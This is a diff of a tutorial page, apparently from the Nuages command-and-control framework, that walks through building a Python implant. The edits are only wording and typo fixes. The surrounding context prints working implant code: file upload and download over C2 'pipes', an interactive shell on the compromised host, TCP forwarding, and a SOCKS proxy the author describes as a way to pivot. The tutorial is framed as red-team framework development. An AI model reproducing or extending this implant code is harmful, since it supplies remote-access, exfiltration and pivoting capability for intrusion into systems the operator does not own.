@@ -328,10 +328,10 @@ Nuages Pipes are virtual streams that implants and client can communicate with t
 
 Nuages Pipes can be read from and/or written to, and can be connected to any NodeJs Stream objects such as files, process input/output, TCP Sockets etc. 
 
-Nuages Pipes can creates virtual streams between Implant and Server, or between Client and Implant.
+Nuages Pipes can create virtual streams between Implant and Server, or between Client and Implant.
 
 ### Download
-To implement a download job, we will be reading from a Nuages pipe and outputting it's result to a Python file writer stream. Let's implement a pipe2stram method first:
+To implement a download job, we will be reading from a Nuages pipe and outputting its result to a Python file writer stream. Let's implement a **pipe2stram** method first:
 
 ```python
 def pipe2stream(self, pipe_id, stream, bytesWanted):
@@ -354,7 +354,7 @@ def pipe2stream(self, pipe_id, stream, bytesWanted):
             stream.write(buffer)
             time.sleep(refreshrate)
 ```
-Now that we have the pipe2stream method, the download job is very easy to implement:
+Now that we have the **pipe2stream** method, the download job is very easy to implement:
 
 ```python
 def do_download(self, job):
@@ -370,7 +370,7 @@ def do_download(self, job):
         target = job["payload"]["options"]["file"]
     # We open the file stream
     with open(target, "wb") as fs:
-        # We use the pipe2stream to pipe the Nuages pipe into the filestream
+        # We use pipe2stream to pipe the Nuages pipe into the filestream
         self.pipe2stream(job["payload"]["options"]["pipe_id"], fs, job["payload"]["options"]["length"])    
         self.jobResult(job["_id"], fs.name, False)
 ```
@@ -378,8 +378,8 @@ Files can now be downloaded to the implant:
 ![DOWNLOAD](https://user-images.githubusercontent.com/19682240/80869482-a9b93580-8c6e-11ea-9ace-f986cd505264.png)
 
 ### Upload
-Uploads will use a similar logic as Downloads except we will pipe the file stream to the pipe this time.
-We can start by implementing the stream2pipe method:
+Uploads will use a similar logic as Downloads except we will pipe the file stream to the Nuages pipe this time.
+We can start by implementing the **stream2pipe** method:
 
 ```python
 def stream2pipe(self, pipe_id, stream):
@@ -399,7 +399,7 @@ def stream2pipe(self, pipe_id, stream):
         self.nuages.POST("io", json.dumps(body))
         time.sleep(refreshrate)
 ```
-Similarly, now that we have the stream2pipe method, it is very simple to write the do_upload method:
+Similarly, now that we have the **stream2pipe** method, it is very simple to write the do_upload method:
 
 ```python
 def do_upload(self, job):
@@ -419,6 +419,7 @@ Our Implant can now upload files:
 
 ## Implementing Complex Jobs
 We have a basic implant, with code execution, upload and download. Let's move on to more interesting features!
+
 These final three payloads are using bidirectional Nuages Pipes.
 
 ### Interactive
@@ -469,7 +470,7 @@ def pipe_readwrite(self, pipe_id, data):
     return buffer
 ```
 
-This two methods will make writing do_interactive easier. It ended up being pretty tricky to write this method as python blocks on read attempts to a process' stdout. The solution was to create a separate thread to read from stdout and place the output in a queue.
+This two methods will make writing **do_interactive** easier. It ended up being pretty tricky to write this method as python blocks on read attempts to a process' stdout. The solution was to create a separate thread to read from stdout and place the output in a queue.
 
 ```python
 def enqueue_output(proc, queue):
@@ -492,9 +493,9 @@ def do_interactive(self, job):
                             stdout=subprocess.PIPE,
                             stderr=subprocess.STDOUT)
         pipe_id = job["payload"]["options"]["pipe_id"]
-        # We create a queue to communicate with enqueuing thread
+        # We create a queue to communicate with the enqueuing thread
         queue = Queue()
-        # We create a thread that reads from the process and put the bytes in the queues
+        # We create a thread that reads from the process and put the bytes in the queue
         # This is necessary as python blocks on process.stdout.read() operations
         t = Thread(target=enqueue_output, args=(proc, queue))
         t.daemon = True
@@ -503,7 +504,7 @@ def do_interactive(self, job):
         try:
             # While the process is still running
             while(proc.poll() == None):
-                # If there are bytes in the queue, they come from stdout
+                # If there are bytes in the queue, they come from stdout/stderr
                 try:  line += queue.get_nowait()
                 except Empty:
                     if(len(line) == 0):
@@ -528,7 +529,7 @@ I think the result is pretty cool:
 ![Interactive](https://user-images.githubusercontent.com/19682240/80870359-f18e8b80-8c73-11ea-9758-9f227ca6f3e2.png)
 
 ### TCP Forwarding
-The logic behind TCP forwarding is similar to the interactive payload. We will open a client TCP stream and sync it with a Nuages pipe bidirectionally. We can reuse the pipe_read and pipe_readwrite methods.
+The logic behind TCP forwarding is similar to the interactive payload. We will open a client TCP stream and sync it with a Nuages pipe bidirectionally. We can reuse the **pipe_read** and **pipe_readwrite** methods.
 
 ```Python
 def do_tcp_fwd(self, job):
@@ -572,14 +573,14 @@ def do_tcp_fwd(self, job):
                     time.sleep(refreshrate)
                     s.sendall(inbuff)
     except Exception as e:
-            # If the pipe has been deleted
+        # If the pipe has been deleted
         if(str(e) == "404"):
             self.jobResult(job["_id"], "Client closed connection", False)
             return
         else:
             raise(e)
 ```
-That was a lot simpler than expected! We can now use our implant to pivot:
+That was a lot simpler than expected! We can now use our implant to pivot over tcp:
 ![TCP](https://user-images.githubusercontent.com/19682240/80870680-12f07700-8c76-11ea-9700-f7ed969aae16.png)
 
 ### Socks
@@ -588,7 +589,7 @@ We need two final pipe method:
  - **pipe_readbytes**: This method reads an exact number of bytes from the Nuage pipes
  - **pipe_write**: This method writes to the pipe without reading
 
-These method will help when implementing the socks handshakes as we can control the amount of data sent/received.
+These method will help when implementing the socks handshakes as we need to control the amount of data sent/received.
 ```Python
 def pipe_readbytes(self, pipe_id, bytesWanted):
     buffersize = int(self.config["buffersize"])
@@ -605,7 +606,7 @@ def pipe_readbytes(self, pipe_id, bytesWanted):
             # We append the read data to our buffer
             buffer += base64.b64decode(response["out"])
             time.sleep(refreshrate)
-        # We return the buffer
+    # We return the buffer
     return buffer
 
 def pipe_write(self, pipe_id, data):
@@ -627,7 +628,9 @@ def pipe_write(self, pipe_id, data):
         self.nuages.POST("io", json.dumps(body))
         time.sleep(refreshrate)
 ```
-Now we can implement the socks 4/5 protocols and apply the same logic as the TCP forwarding payload once the connection is established. I will truncate the function to only show the SOCKS4 implementation in the page, but the full function isbe available in the Implants directory of Nuages.
+Now we can implement the socks 4/5 protocols and apply the same logic as the TCP forwarding payload once the connection is established. 
+
+The function is truncated to only show the SOCKS4 implementation in the page, but the full function is available in the Implants directory of Nuages.
 
 ```Python
 def do_socks(self, job):
@@ -660,11 +663,11 @@ def do_socks(self, job):
             # We establish the connection
             s.connect((host, port))
         except Exception as e:
-            # We complete the handshake
+            # We complete the handshake with failure
             wBuffer = bytes([0, 91]) + ipv4 + buffPort
             self.pipe_write(pipe_id, wBuffer)
             raise(e)
-        # We complete the handshake
+        # We complete the handshake with success
         wBuffer = bytes([0, 90]) + ipv4 + buffPort
         self.pipe_write(pipe_id, wBuffer)
     s.settimeout(refreshrate)
@@ -675,7 +678,9 @@ And our last payload is complete!
 
 
 ## Conclusion
-We have completed the Implant with all the features we wanted. It took about 5/6 hours to write, which I think is pretty fast given all the features implemented. Of course this is not a weaponized implant but I think it's a good POC and a good introduction to Nuages development.
+We have completed the Implant with all the features we wanted. It took about 5 hours to write, which I think is pretty fast given the features implemented. 
+
+Of course this is not a weaponized implant but I think it's a decent POC and a good introduction to Nuages development.
 
 The Full Implant can be found here: https://github.com/p3nt4/Nuages/blob/master/Implants/NuagesPythonImplant/NuagesPythonImplant.py
 
